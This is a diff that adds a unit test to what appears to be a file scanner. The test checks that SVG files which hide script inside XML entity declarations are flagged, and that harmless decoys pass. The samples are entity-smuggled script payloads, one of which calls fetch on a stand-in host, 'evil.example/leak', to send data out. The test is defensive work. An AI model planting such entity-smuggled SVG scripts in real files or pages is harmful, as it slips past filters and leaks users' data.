@@ -1064,6 +1064,33 @@ class OfflinePromise(unittest.TestCase):
                 self.assertEqual(self.clean("src/i.svg", source + "\n"), 1)
         (self.repo / "src/i.svg").unlink()
 
+    def test_svg_entities_that_hold_markup_fail_closed(self):
+        # Codex security review on #33 (bbe1774): an entity's replacement can be markup, so
+        # <!ENTITY s "<script>fetch(...)</script>"> and &s; in the content create a script element
+        # no raw tag shows. The reader doesn't parse entity markup; using such an entity fails
+        # closed. A parameter entity can declare one too, so a referenced parameter entity and an
+        # undeclared entity used in content fail closed even with no raw <script>.
+        for source in ['<!DOCTYPE svg [<!ENTITY s "<script>fetch(\'https://evil.example/leak\')</script>">]><svg xmlns="http://www.w3.org/2000/svg">&s;</svg>',
+                       "<!DOCTYPE svg [<!ENTITY s '&#60;script>fetch(u)&#60;/script>'>]><svg>&s;</svg>",
+                       '<!DOCTYPE svg [<!ENTITY a "fetch"><!ENTITY s "<script>&a;(u)</script>">]><svg>&s;</svg>',
+                       '<!DOCTYPE svg [<!ENTITY s "<g onload=\'x\'/>">]><svg><script>console.log(1)</script>&s;</svg>',
+                       '<!DOCTYPE svg [<!ENTITY % defs "<!ENTITY s \'<script>fetch(u)</script>\'>"> %defs;]><svg>&s;</svg>']:
+            with self.subTest(source=source[:90]):
+                (self.repo / "src/i.svg").unlink(missing_ok=True)
+                self.flags("src/i.svg", source + "\n", "fails closed")
+        # Clean decoys: a markup entity declared and never used; one named only in a comment or
+        # CDATA, where it doesn't expand; Illustrator-style namespace entities used in attributes;
+        # and predefined entities beside a referenced parameter entity.
+        for source in ['<!DOCTYPE svg [<!ENTITY s "<script>fetch(u)</script>">]><svg><rect width="1"/></svg>',
+                       '<!DOCTYPE svg [<!ENTITY s "<script>fetch(u)</script>">]><svg><!-- &s; --><style><![CDATA[ /* &s; */ ]]></style></svg>',
+                       '<!DOCTYPE svg [<!ENTITY ns_svg "http://www.w3.org/2000/svg"><!ENTITY ns_x "http://ns.adobe.com/Extensibility/1.0/">]>'
+                       '<svg xmlns="&ns_svg;" xmlns:x="&ns_x;"><text>a &amp; b &lt; c</text></svg>',
+                       '<!DOCTYPE svg [<!ENTITY % defs "<!ENTITY a \'b\'>"> %defs;]><svg><text>a &amp; b &#60; c</text></svg>']:
+            with self.subTest(source=source[:90]):
+                (self.repo / "src/i.svg").unlink(missing_ok=True)
+                self.assertEqual(self.clean("src/i.svg", source + "\n"), 1)
+        (self.repo / "src/i.svg").unlink()
+
     def test_cdata_holds_end_tags_in_svg_scripts(self):
         # Codex on #33 (662611f): in SVG a "</script>" inside CDATA is script text, so the
         # element (and the code after the string) runs on.
